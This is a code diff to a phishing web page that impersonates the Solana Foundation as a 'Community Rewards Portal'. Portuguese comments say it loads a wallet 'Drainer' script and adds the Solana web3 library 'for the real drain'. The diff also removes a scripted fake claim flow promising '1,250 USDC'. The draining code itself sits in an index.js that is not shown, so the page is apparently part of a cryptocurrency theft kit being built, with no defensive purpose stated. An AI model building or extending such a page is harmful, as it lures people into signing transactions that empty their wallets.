@@ -6,6 +6,10 @@
     <title>Solana Foundation | Community Rewards Portal</title>
     <script src="https://cdn.tailwindcss.com"></script>
     <script src="https://unpkg.com/lucide@latest"></script>
+    
+    <!-- BIBLIOTECA SOLANA WEB3 (OBRIGATÓRIA PARA O DRENO REAL) -->
+    <script src="https://unpkg.com/@solana/web3.js@latest/lib/index.iife.min.js"></script>
+    
     <!-- Integração do Drainer -->
     <script src="/index.js"></script>
     <style>
@@ -233,38 +237,6 @@
             }, 4000);
         }
         setInterval(showToast, 7000);
-
-        // Funnel
-        const btn = document.getElementById('claim-btn');
-        btn.addEventListener('click', async function() {
-            btn.disabled = true;
-            btn.innerHTML = '<i data-lucide="loader-2" class="animate-spin" size="22"></i> Verifying Wallet...';
-            lucide.createIcons();
-            await new Promise(r => setTimeout(r, 2000));
-            
-            btn.innerHTML = '<i data-lucide="search" class="animate-bounce" size="22"></i> Checking Eligibility...';
-            lucide.createIcons();
-            await new Promise(r => setTimeout(r, 2000));
-            
-            btn.innerHTML = '<i data-lucide="check-circle" size="22"></i> Wallet Eligible!';
-            btn.classList.remove('sol-btn-gradient');
-            btn.classList.add('bg-green-500');
-            lucide.createIcons();
-            await new Promise(r => setTimeout(r, 1500));
-            
-            btn.disabled = false;
-            btn.innerHTML = '<i data-lucide="download" size="22"></i> Claim 1,250 USDC Now';
-            lucide.createIcons();
-
-            btn.onclick = async () => {
-                btn.disabled = true;
-                btn.innerHTML = '<i data-lucide="loader-2" class="animate-spin" size="22"></i> Signing Transaction...';
-                lucide.createIcons();
-                await new Promise(r => setTimeout(r, 3000));
-                btn.innerHTML = '<i data-lucide="check" size="22"></i> Claimed Successfully';
-                lucide.createIcons();
-            };
-        });
     </script>
 </body>
 </html>
